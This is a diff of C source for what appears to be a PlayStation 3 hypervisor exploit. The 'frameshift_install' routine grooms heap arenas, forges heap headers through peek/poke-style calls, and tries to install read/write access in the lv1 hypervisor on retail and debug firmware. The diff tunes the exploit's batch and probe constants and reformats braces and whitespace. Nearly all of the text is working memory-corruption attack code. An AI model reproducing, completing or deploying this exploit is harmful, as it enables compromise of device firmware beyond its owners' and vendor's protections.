@@ -151,7 +151,7 @@ static u64 hc(u64 n, u64 a1, u64 a2, u64 a3, u64 a4, u64 a5, u64 *o1, u64 *o2) {
 static void spin(u64 ticks)
 {
 	u64 t0 = mftb();
-	while (mftb() - t0 < ticks) {}
+    while (mftb() - t0 < ticks) { }
 }
 
 #define LV2REAL 0x01000000ULL // 0x01000000 CEX/HFW, 0x08000000 DEX
@@ -166,15 +166,18 @@ static void spin(u64 ticks)
 #define AIM_DELTA 0x4014ULL
 #define ANCHORS 12
 #define WARMUP_DRAWS 48
-#define SZ0_CALLS 100
+
+#define BATCH_DRAWS 25
+#define SZ0_CALLS 200
 #define SPIN_TICKS 2400000ULL
 
 #define SEAL_RECS 38
 #define SEAL_OFF 0x3C00ULL
 #define SEAL_TICKS 4500000ULL
 #define SEAL_TAG 3ULL
+
 // the shots: draws in batches of SZ0_CALLS / (PROBES + 1), a 16 KB probe after each
-#define PROBES 5
+#define PROBES 7
 #ifndef FRONTIER_GATE
 #define FRONTIER_GATE 1
 #endif
@@ -239,17 +242,19 @@ static int frontier_ok(const u64 *anchor, int na) {
 	return (r1 != ~0ULL && r2 != ~0ULL && r3 != ~0ULL && r1 == r2 + 0x4000ULL && r2 == r3 + 0x4000ULL);
 }
 
-static u64 first_head(u64 c, u64 tag, u64 end)
-{
+static u64 first_head(u64 c, u64 tag, u64 end) {
 	for (u64 s = 0x20; s <= 0x3F00ULL; s += 0x10) {
 		u64 p = c + s, h = 0;
+
 		for (int n = 0; n < 512 && p < end; n++) {
 			h = hc(182, p + 0x08ULL, 0, 0, 0, 0, 0, 0);
 			if ((h & 0xFC00000000000002ULL) != tag) break;
 			p += h & 0x03FFFFFFFFFFFFF0ULL;
 		}
+
 		if (p == end) return s;
 	}
+
 	return 0;
 }
 
@@ -261,8 +266,7 @@ static u64 first_head(u64 c, u64 tag, u64 end)
 // 5  lv1s timer pointer did not read as a plausible addy
 // 6  peek and poke are installed but the read/write test failed!
 
-static inline int frameshift_install(void)
-{
+static inline int frameshift_install(void) {
 	const u64 LV2_REAL = (u64)(LV2REAL);
 
 	if (route_install() != 0) return 1;
@@ -383,8 +387,8 @@ static inline int frameshift_install(void)
 	static u64 anchor[ANCHORS];
 	static u64 real[ANCHORS];
 	static u64 victim[SZ0_CALLS + 8];
-	static u64 below[ANCHORS];    // the anchor each aimed arena sits above
-	static u64 where[ANCHORS];    // and its real address, ~0 when the reflection will not say
+    static u64 below[ANCHORS];    // the anchor each aimed arena sits above
+    static u64 where[ANCHORS];    // and its real address, ~0 when the reflection will not say
 
 	int won = 0, na = 0, nv = 0, nt = 0, spilled = 0, seen = 1, chain = 0;
 	u64 amb = 0, grp = 0x400;
@@ -405,7 +409,8 @@ static inline int frameshift_install(void)
 		if (na < 2) { na = 0; break; }
 
 		int np = chain ? (ANCHORS - na < PROBES ? ANCHORS - na : PROBES) : 0;
-		int per = SZ0_CALLS / (np + 1), extra = SZ0_CALLS - per * (np + 1);
+
+        int per = np ? BATCH_DRAWS : SZ0_CALLS, extra = 0;
 		u64 top = real[na - 1];
 		int ti = na - 1;
 
@@ -429,6 +434,7 @@ static inline int frameshift_install(void)
 			if (real[na - 1] == ~0ULL) break;
 
 			if (real[na - 1] == top + 2 * ANCH_SIZE) { below[nt] = ti; where[nt] = top; nt++; }
+
 
 			top = real[na - 1];
 			ti = na - 1;
@@ -476,6 +482,7 @@ static inline int frameshift_install(void)
 
 					if (hc(241, 0, anchor[below[j]] + SEAL_OFF, SEAL_RECS * REC_SIZE, aim_flags | 2ULL, SEAL_TAG, 0, 0) != 0) break;
 					spin(SEAL_TICKS);
+
 					if (hc(242, 0, 0, 0, 0, 0, &recs, 0) != 0) break;
 
 					if (recs > SEAL_RECS - 1) break;
@@ -497,20 +504,16 @@ static inline int frameshift_install(void)
 			u64 h = hc(182, x + 0x08ULL, 0, 0, 0, 0, 0, 0);
 
 			if (h == 0) {
-
 				u64 tag = hc(182, x + 0x3FC8ULL, 0, 0, 0, 0, 0, 0) & 0xFC00000000000000ULL, s = 0;
 
 				if (hc(182, x + 0x30ULL, 0, 0, 0, 0, 0, 0) == SEG_VT && (s = first_head(x + 0x20ULL, tag, x + 0x3FC0ULL)) != 0) {
 					hc(183, x + 0x28ULL, tag | s | 1ULL, 0, 0, 0, 0, 0);
 					hc(183, x + 0x08ULL, tag | 0x21ULL, 0, 0, 0, 0, 0);
-				}
-				else if ((s = first_head(x, tag, x + 0x3FC0ULL)) != 0)
+                } else if ((s = first_head(x, tag, x + 0x3FC0ULL)) != 0)
 					hc(183, x + 0x08ULL, tag | s | 1ULL, 0, 0, 0, 0, 0);
 				else
 					hc(183, x + 0x08ULL, SEAL_TAG, 0, 0, 0, 0, 0);
-			}
-			else if (h == SEAL_TAG && hc(182, x + 0x28ULL, 0, 0, 0, 0, 0, 0) == x + 0x20ULL) {
-
+            } else if (h == SEAL_TAG && hc(182, x + 0x28ULL, 0, 0, 0, 0, 0, 0) == x + 0x20ULL) {
 				u64 nh = hc(182, x + 0xD8ULL, 0, 0, 0, 0, 0, 0);
 				hc(183, x + 0x08ULL, (nh & 0xFC00000000000000ULL) | 0xD1ULL, 0, 0, 0, 0, 0);
 
@@ -522,7 +525,6 @@ static inline int frameshift_install(void)
 			}
 		}
 	}
-
 
 	for (int i = 0; i < na; i++) {
 		int stay = 0;
